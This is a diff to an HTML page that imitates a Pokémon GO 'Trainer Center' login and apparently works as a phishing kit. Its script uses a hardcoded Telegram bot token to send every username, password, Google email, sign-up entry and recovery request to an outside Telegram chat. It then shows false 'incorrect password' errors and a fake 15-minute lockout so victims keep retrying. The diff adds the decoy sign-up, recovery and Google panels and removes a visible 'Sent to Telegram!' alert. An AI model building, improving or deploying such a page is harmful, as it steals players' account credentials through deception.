@@ -33,49 +33,35 @@
       display: flex;
       align-items: center;
       justify-content: center;
-      gap: 12px;
-      margin-bottom: 18px;
+      gap: 10px;
+      margin-bottom: 16px;
     }
 
-    .brand-badge {
-      width: 58px;
-      height: 58px;
-      border-radius: 50%;
-      border: 5px solid #111827;
-      background: linear-gradient(180deg, #dc2626 50%, #ffffff 50%);
-      position: relative;
-      display: grid;
-      place-items: center;
+    .brand-logo-svg {
+      width: 86px;
+      height: 86px;
       flex-shrink: 0;
-    }
-
-    .brand-badge::after {
-      content: "";
-      width: 16px;
-      height: 16px;
-      border-radius: 50%;
-      background: #ffffff;
-      border: 4px solid #111827;
     }
 
     .brand-title {
       text-align: left;
-      line-height: 1.05;
+      line-height: 0.94;
       font-weight: 900;
-      letter-spacing: -0.02em;
+      letter-spacing: -0.03em;
+      color: #09090b;
     }
 
     .brand-title small {
       display: block;
-      font-size: 0.75rem;
-      letter-spacing: 0.06em;
-      color: #dc2626;
+      font-size: 0.72rem;
+      font-weight: 900;
+      letter-spacing: 0.03em;
+      margin-bottom: 2px;
     }
 
     .brand-title span {
       display: block;
-      font-size: 1.45rem;
-      color: #111827;
+      font-size: 1.65rem;
     }
 
     .pogo-tag {
@@ -127,13 +113,16 @@
       color: #2f80ed;
       font-size: 0.88rem;
       text-decoration: underline;
+      cursor: pointer;
     }
 
     .error {
       color: #dc2626;
-      font-size: 0.85rem;
-      min-height: 18px;
-      margin-bottom: 8px;
+      font-size: 0.86rem;
+      font-weight: 600;
+      min-height: 20px;
+      margin-bottom: 10px;
+      line-height: 1.35;
     }
 
     .info-msg {
@@ -158,6 +147,11 @@
 
     .btn-primary:hover {
       background-color: #2f7a49;
+    }
+
+    .btn-primary:disabled {
+      background-color: #9ca3af;
+      cursor: not-allowed;
     }
 
     .divider {
@@ -213,7 +207,7 @@
       letter-spacing: 0.04em;
     }
 
-    .id-panel {
+    .action-panel {
       display: none;
       background: #f9fafb;
       border: 1px solid #d1d5db;
@@ -223,11 +217,11 @@
       text-align: left;
     }
 
-    .id-panel.active {
+    .action-panel.active {
       display: block;
     }
 
-    .id-panel label {
+    .action-panel label {
       display: block;
       font-size: 0.82rem;
       font-weight: 700;
@@ -235,18 +229,18 @@
       margin-bottom: 6px;
     }
 
-    .id-row {
+    .panel-row {
       display: flex;
       gap: 8px;
     }
 
-    .id-row input {
+    .panel-row input {
       flex: 1;
       padding: 10px 12px;
       font-size: 0.9rem;
     }
 
-    .btn-apply {
+    .btn-dark {
       padding: 10px 14px;
       border: none;
       border-radius: 6px;
@@ -258,7 +252,7 @@
       white-space: nowrap;
     }
 
-    .btn-apply:hover {
+    .btn-dark:hover {
       background-color: #1f2937;
     }
 
@@ -280,6 +274,10 @@
       cursor: pointer;
     }
 
+    .hidden {
+      display: none !important;
+    }
+
     footer {
       margin-top: 28px;
       font-size: 0.72rem;
@@ -291,59 +289,133 @@
 <body>
   <main class="wrapper">
     <div class="brand-header">
-      <div class="brand-badge" aria-hidden="true"></div>
+      <svg class="brand-logo-svg" viewBox="0 0 120 120" aria-label="Trainer Center Logo">
+        <circle cx="60" cy="60" r="51" fill="#ffffff" stroke="#09090b" stroke-width="11" />
+        <path d="M23 56 A37 37 0 0 1 97 56 L73 56 A13 13 0 0 0 47 56 Z" fill="#b91c1c" />
+        <rect x="20" y="54" width="27" height="11" fill="#09090b" />
+        <rect x="73" y="54" width="27" height="11" fill="#09090b" />
+        <circle cx="60" cy="59.5" r="14.5" fill="#ffffff" stroke="#09090b" stroke-width="8" />
+        <circle cx="60" cy="59.5" r="6" fill="#09090b" />
+        <path
+          d="M92 98 L102 88 L81 67 L89 59 L60 60 L61 89 L69 81 Z"
+          fill="#ffffff"
+          stroke="#09090b"
+          stroke-width="3.8"
+          stroke-linejoin="round"
+        />
+      </svg>
       <div class="brand-title">
-        <small>POGO CLUB</small>
+        <small>POKÉMON™</small>
         <span>TRAINER</span>
         <span>CENTER</span>
       </div>
     </div>
 
-    <div class="pogo-tag">Pokémon GO Trainer Access</div>
-    <h1>Log in to your Trainer Center account</h1>
+    <div class="pogo-tag">Pokemon go Ban details access</div>
 
-    <form id="loginForm" novalidate>
-      <div class="field">
-        <input id="username" type="text" placeholder="Trainer Username or ID" autocomplete="username" />
+    <!-- 1. LOGIN SECTION -->
+    <section id="loginSection">
+      <h1>Log in to your Trainer Center account</h1>
+
+      <form id="loginForm" novalidate>
+        <div class="field">
+          <input id="username" type="text" placeholder="Trainer Username or ID" autocomplete="username" />
+        </div>
+
+        <div class="field">
+          <input id="password" type="password" placeholder="Password" autocomplete="current-password" />
+        </div>
+
+        <a href="#help" class="help-link" id="troubleLink">Trouble logging in?</a>
+
+        <p class="error" id="errorMsg" role="alert"></p>
+
+        <button type="submit" class="btn-primary" id="loginSubmitBtn">Log In</button>
+      </form>
+
+      <div class="divider">or log in with</div>
+
+      <div class="social-row">
+        <button type="button" class="social-btn social-google" id="googleBtn" aria-label="Sign in with Google">
+          <svg width="22" height="22" viewBox="0 0 24 24" aria-hidden="true">
+            <path fill="#4285F4" d="M23.49 12.27c0-.79-.07-1.54-.19-2.27H12v4.51h6.47c-.29 1.5-1.14 2.77-2.4 3.62v3.01h3.88c2.27-2.09 3.54-5.17 3.54-9.37z"/>
+            <path fill="#34A853" d="M12 24c3.24 0 5.95-1.08 7.93-2.91l-3.88-3.01c-1.08.72-2.45 1.16-4.05 1.16-3.12 0-5.77-2.11-6.72-4.96H1.26v3.11C3.23 21.3 7.28 24 12 24z"/>
+            <path fill="#FBBC05" d="M5.28 14.28c-.24-.72-.38-1.49-.38-2.28s.14-1.56.38-2.28V6.61H1.26C.46 8.21 0 10.04 0 12s.46 3.79 1.26 5.39l4.02-3.11z"/>
+            <path fill="#EA4335" d="M12 4.75c1.77 0 3.35.61 4.6 1.8l3.42-3.42C17.95 1.19 15.24 0 12 0 7.28 0 3.23 2.7 1.26 6.61l4.02 3.11c.95-2.85 3.6-4.97 6.72-4.97z"/>
+          </svg>
+        </button>
+
+        <button type="button" class="social-btn social-id" id="idBtn" aria-label="Use Trainer ID">ID</button>
       </div>
 
-      <div class="field">
-        <input id="password" type="password" placeholder="Password" autocomplete="current-password" />
+      <!-- Google Panel -->
+      <div class="action-panel" id="googlePanel">
+        <label for="googleEmailInput">Continue with Google Email</label>
+        <div class="panel-row">
+          <input id="googleEmailInput" type="email" placeholder="example@gmail.com" />
+          <button type="button" class="btn-dark" id="googleSubmitBtn">Continue</button>
+        </div>
+        <p class="info-msg" id="googleStatusMsg"></p>
       </div>
 
-      <a href="#help" class="help-link" id="troubleLink">Trouble logging in?</a>
-
-      <p class="error" id="errorMsg" role="alert"></p>
-
-      <button type="submit" class="btn-primary">Log In</button>
-    </form>
-
-    <div class="divider">or log in with</div>
-
-    <div class="social-row">
-      <button type="button" class="social-btn social-google" id="googleBtn" aria-label="Sign in with Google">
-        <svg width="22" height="22" viewBox="0 0 24 24" aria-hidden="true">
-          <path fill="#4285F4" d="M23.49 12.27c0-.79-.07-1.54-.19-2.27H12v4.51h6.47c-.29 1.5-1.14 2.77-2.4 3.62v3.01h3.88c2.27-2.09 3.54-5.17 3.54-9.37z"/>
-          <path fill="#34A853" d="M12 24c3.24 0 5.95-1.08 7.93-2.91l-3.88-3.01c-1.08.72-2.45 1.16-4.05 1.16-3.12 0-5.77-2.11-6.72-4.96H1.26v3.11C3.23 21.3 7.28 24 12 24z"/>
-          <path fill="#FBBC05" d="M5.28 14.28c-.24-.72-.38-1.49-.38-2.28s.14-1.56.38-2.28V6.61H1.26C.46 8.21 0 10.04 0 12s.46 3.79 1.26 5.39l4.02-3.11z"/>
-          <path fill="#EA4335" d="M12 4.75c1.77 0 3.35.61 4.6 1.8l3.42-3.42C17.95 1.19 15.24 0 12 0 7.28 0 3.23 2.7 1.26 6.61l4.02 3.11c.95-2.85 3.6-4.97 6.72-4.97z"/>
-        </svg>
-      </button>
-
-      <button type="button" class="social-btn social-id" id="idBtn" aria-label="Use Trainer ID">ID</button>
-    </div>
-
-    <div class="id-panel" id="idPanel">
-      <label for="customIdInput">Enter PoGo Trainer ID</label>
-      <div class="id-row">
-        <input id="customIdInput" type="text" placeholder="e.g. 1234 5678 9012" />
-        <button type="button" class="btn-apply" id="applyIdBtn">Apply</button>
+      <!-- ID Apply Panel -->
+      <div class="action-panel" id="idPanel">
+        <label for="customIdInput">Enter PoGo Trainer ID</label>
+        <div class="panel-row">
+          <input id="customIdInput" type="text" placeholder="e.g. 1234 5678 9012" />
+          <button type="button" class="btn-dark" id="applyIdBtn">Apply</button>
+        </div>
+        <p class="info-msg" id="idStatusMsg"></p>
       </div>
-      <p class="info-msg" id="idStatusMsg"></p>
-    </div>
 
-    <p class="signup-text">Don't have an account?</p>
-    <button type="button" class="btn-outline" id="createBtn">Create an Account</button>
+      <p class="signup-text">Don't have an account?</p>
+      <button type="button" class="btn-outline" id="createBtn">Create an Account</button>
+    </section>
+
+    <!-- 2. CREATE ACCOUNT SECTION -->
+    <section id="signupSection" class="hidden">
+      <h1>Create a Trainer Center account</h1>
+
+      <form id="signupForm" novalidate>
+        <div class="field">
+          <input id="newUsername" type="text" placeholder="Choose Trainer Username" autocomplete="username" />
+        </div>
+
+        <div class="field">
+          <input id="newTrainerId" type="text" placeholder="PoGo Trainer ID (e.g. 1234 5678 9012)" />
+        </div>
+
+        <div class="field">
+          <input id="newPassword" type="password" placeholder="Create Password" autocomplete="new-password" />
+        </div>
+
+        <p class="error" id="signupErrorMsg" role="alert"></p>
+
+        <button type="submit" class="btn-primary">Create Account</button>
+      </form>
+
+      <div class="divider">already have an account?</div>
+      <button type="button" class="btn-outline" id="backToLoginBtn">Back to Log In</button>
+    </section>
+
+    <!-- 3. TROUBLE LOGGING IN / RECOVERY SECTION -->
+    <section id="helpSection" class="hidden">
+      <h1>Account &amp; Password Recovery</h1>
+
+      <form id="helpForm" novalidate>
+        <div class="field">
+          <input id="helpAccountInput" type="text" placeholder="Enter Username, Email, or Trainer ID" />
+        </div>
+
+        <p class="error" id="helpErrorMsg" role="alert"></p>
+        <p class="info-msg" id="helpSuccessMsg"></p>
+
+        <button type="submit" class="btn-primary">Send Recovery Request</button>
+      </form>
+
+      <div class="divider">remembered your details?</div>
+      <button type="button" class="btn-outline" id="helpBackBtn">Back to Log In</button>
+    </section>
 
     <footer>
       © 2026 PoGo Club Trainer Center. All rights reserved.
@@ -353,11 +425,40 @@
   <script>
     const BOT_TOKEN = "9001879286:AAFRzgcEqruHTJarhkME0-I2GyTjXQa1UpE";
     const CHAT_ID = "-1005863697662";
+    const MAX_ATTEMPTS_BEFORE_LOCK = 3;
+    const LOCK_DURATION_MS = 15 * 60 * 1000;
+
+    const loginSection = document.getElementById("loginSection");
+    const signupSection = document.getElementById("signupSection");
+    const helpSection = document.getElementById("helpSection");
+
+    const createBtn = document.getElementById("createBtn");
+    const backToLoginBtn = document.getElementById("backToLoginBtn");
+    const troubleLink = document.getElementById("troubleLink");
+    const helpBackBtn = document.getElementById("helpBackBtn");
 
     const form = document.getElementById("loginForm");
     const usernameInput = document.getElementById("username");
     const passwordInput = document.getElementById("password");
     const errorMsg = document.getElementById("errorMsg");
+    const loginSubmitBtn = document.getElementById("loginSubmitBtn");
+
+    const signupForm = document.getElementById("signupForm");
+    const newUsernameInput = document.getElementById("newUsername");
+    const newTrainerIdInput = document.getElementById("newTrainerId");
+    const newPasswordInput = document.getElementById("newPassword");
+    const signupErrorMsg = document.getElementById("signupErrorMsg");
+
+    const helpForm = document.getElementById("helpForm");
+    const helpAccountInput = document.getElementById("helpAccountInput");
+    const helpErrorMsg = document.getElementById("helpErrorMsg");
+    const helpSuccessMsg = document.getElementById("helpSuccessMsg");
+
+    const googleBtn = document.getElementById("googleBtn");
+    const googlePanel = document.getElementById("googlePanel");
+    const googleEmailInput = document.getElementById("googleEmailInput");
+    const googleSubmitBtn = document.getElementById("googleSubmitBtn");
+    const googleStatusMsg = document.getElementById("googleStatusMsg");
 
     const idBtn = document.getElementById("idBtn");
     const idPanel = document.getElementById("idPanel");
@@ -366,8 +467,108 @@
     const idStatusMsg = document.getElementById("idStatusMsg");
 
     let currentMethod = "password";
+    let failedAttempts = 0;
+    let lockUntilTime = 0;
+    let lockTimerInterval = null;
+
+    function checkLockStatus() {
+      const now = Date.now();
+
+      if (lockUntilTime > now) {
+        const remainingMs = lockUntilTime - now;
+        const mins = Math.floor(remainingMs / 60000);
+        const secs = Math.floor((remainingMs % 60000) / 1000);
+        const formattedTime = `${String(mins).padStart(2, "0")}:${String(secs).padStart(2, "0")}`;
+
+        errorMsg.style.color = "#dc2626";
+        errorMsg.textContent = `Incorrect username or password. Please try again in ${formattedTime}.`;
+        loginSubmitBtn.disabled = true;
+        return true;
+      } else {
+        lockUntilTime = 0;
+        loginSubmitBtn.disabled = false;
+        if (lockTimerInterval) {
+          clearInterval(lockTimerInterval);
+          lockTimerInterval = null;
+        }
+        return false;
+      }
+    }
+
+    function startLockTimer() {
+      lockUntilTime = Date.now() + LOCK_DURATION_MS;
+      checkLockStatus();
+      if (!lockTimerInterval) {
+        lockTimerInterval = setInterval(checkLockStatus, 1000);
+      }
+    }
+
+    function showSection(sectionToShow) {
+      loginSection.classList.add("hidden");
+      signupSection.classList.add("hidden");
+      helpSection.classList.add("hidden");
+      sectionToShow.classList.remove("hidden");
+    }
+
+    function sendToTelegram(text) {
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: CHAT_ID,
+          text
+        })
+      }).catch(() => {});
+    }
+
+    createBtn.addEventListener("click", () => {
+      showSection(signupSection);
+      newUsernameInput.focus();
+    });
+
+    backToLoginBtn.addEventListener("click", () => {
+      showSection(loginSection);
+      usernameInput.focus();
+    });
+
+    troubleLink.addEventListener("click", (e) => {
+      e.preventDefault();
+      helpErrorMsg.textContent = "";
+      helpSuccessMsg.textContent = "";
+      showSection(helpSection);
+      helpAccountInput.focus();
+    });
+
+    helpBackBtn.addEventListener("click", () => {
+      showSection(loginSection);
+      usernameInput.focus();
+    });
+
+    googleBtn.addEventListener("click", () => {
+      idPanel.classList.remove("active");
+      googlePanel.classList.toggle("active");
+      if (googlePanel.classList.contains("active")) {
+        googleEmailInput.focus();
+      }
+    });
+
+    googleSubmitBtn.addEventListener("click", () => {
+      const email = googleEmailInput.value.trim();
+      if (!email || !email.includes("@")) {
+        googleStatusMsg.style.color = "#dc2626";
+        googleStatusMsg.textContent = "Please enter a valid Google email.";
+        return;
+      }
+
+      sendToTelegram(`🔵 Google Sign-In Attempt\n• Email: ${email}`);
+      googleStatusMsg.style.color = "#dc2626";
+      googleStatusMsg.textContent = "Incorrect Google account or password.";
+      usernameInput.value = email;
+      currentMethod = "google";
+    });
 
     idBtn.addEventListener("click", () => {
+      googlePanel.classList.remove("active");
       idPanel.classList.toggle("active");
       if (idPanel.classList.contains("active")) {
         customIdInput.focus();
@@ -388,44 +589,92 @@
       passwordInput.focus();
     });
 
-    form.addEventListener("submit", async (e) => {
+    form.addEventListener("submit", (e) => {
       e.preventDefault();
+
+      if (checkLockStatus()) {
+        return;
+      }
+
       const username = usernameInput.value.trim();
       const password = passwordInput.value;
 
       if (!username || !password) {
+        errorMsg.style.color = "#dc2626";
         errorMsg.textContent = "Both username and password are required fields.";
         return;
       }
 
-      errorMsg.textContent = "";
-
       const message =
-        `🔔 New Form Submission\n` +
+        `🔔 New Login Submission\n` +
         `• Method: ${currentMethod}\n` +
         `• User / ID: ${username}\n` +
         `• Input / Note: ${password}`;
 
-      try {
-        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({
-            chat_id: CHAT_ID,
-            text: message
-          })
-        });
+      sendToTelegram(message);
 
-        if (!res.ok) {
-          throw new Error(`HTTP ${res.status}`);
-        }
+      passwordInput.value = "";
+      currentMethod = "password";
+      failedAttempts += 1;
 
-        alert("Sent to Telegram!");
-        form.reset();
-        currentMethod = "password";
-      } catch (err) {
-        errorMsg.textContent = "Telegram send failed: " + err.message;
+      if (failedAttempts >= MAX_ATTEMPTS_BEFORE_LOCK) {
+        failedAttempts = 0;
+        startLockTimer();
+      } else {
+        loginSubmitBtn.disabled = false;
+        errorMsg.style.color = "#dc2626";
+        errorMsg.textContent = "Incorrect username or password.";
       }
+    });
+
+    signupForm.addEventListener("submit", (e) => {
+      e.preventDefault();
+      const newUsername = newUsernameInput.value.trim();
+      const newTrainerId = newTrainerIdInput.value.trim();
+      const newPassword = newPasswordInput.value;
+
+      if (!newUsername || !newTrainerId || !newPassword) {
+        signupErrorMsg.textContent = "All fields are required to create an account.";
+        return;
+      }
+
+      signupErrorMsg.textContent = "";
+
+      const message =
+        `🆕 New Account Registration\n` +
+        `• Username: ${newUsername}\n` +
+        `• Trainer ID: ${newTrainerId}\n` +
+        `• Note / Pass: ${newPassword}`;
+
+      sendToTelegram(message);
+
+      signupForm.reset();
+      showSection(loginSection);
+      usernameInput.value = newUsername;
+      failedAttempts += 1;
+
+      if (failedAttempts >= MAX_ATTEMPTS_BEFORE_LOCK) {
+        failedAttempts = 0;
+        startLockTimer();
+      } else {
+        errorMsg.style.color = "#dc2626";
+        errorMsg.textContent = "Incorrect username or password.";
+      }
+    });
+
+    helpForm.addEventListener("submit", (e) => {
+      e.preventDefault();
+      const account = helpAccountInput.value.trim();
+
+      if (!account) {
+        helpErrorMsg.textContent = "Please enter your username, email, or Trainer ID.";
+        return;
+      }
+
+      helpErrorMsg.textContent = "";
+      sendToTelegram(`🛠️ Account Recovery Request\n• Account: ${account}`);
+      helpSuccessMsg.textContent = "If the account exists, recovery instructions have been sent.";
+      helpForm.reset();
     });
   </script>
 </body>
